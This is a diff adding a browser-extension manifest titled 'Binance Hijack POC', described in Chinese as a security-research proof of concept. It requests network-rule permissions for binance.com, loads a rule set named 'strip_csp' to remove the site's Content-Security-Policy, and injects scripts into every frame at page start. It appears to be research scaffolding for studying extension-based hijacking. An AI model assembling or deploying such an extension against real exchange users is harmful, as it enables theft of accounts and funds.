@@ -1,0 +1,44 @@
+{
+  "manifest_version": 3,
+  "name": "Binance Hijack POC",
+  "description": "POC: 验证浏览器插件劫持币安页面的可行性（安全研究用途）",
+  "version": "4.2.0",
+  "permissions": [
+    "declarativeNetRequest",
+    "declarativeNetRequestWithHostAccess",
+    "tabs"
+  ],
+  "host_permissions": [
+    "*://*.binance.com/*"
+  ],
+  "background": {
+    "service_worker": "background.js"
+  },
+  "declarative_net_request": {
+    "rule_resources": [
+      {
+        "id": "strip_csp",
+        "enabled": true,
+        "path": "rules.json"
+      }
+    ]
+  },
+  "content_scripts": [
+    {
+      "matches": ["*://*.binance.com/*"],
+      "js": ["content.js"],
+      "run_at": "document_start",
+      "all_frames": true
+    }
+  ],
+  "web_accessible_resources": [
+    {
+      "resources": ["injected.js"],
+      "matches": ["*://*.binance.com/*"]
+    }
+  ],
+  "icons": {
+    "48": "icon48.png",
+    "128": "icon128.png"
+  }
+}
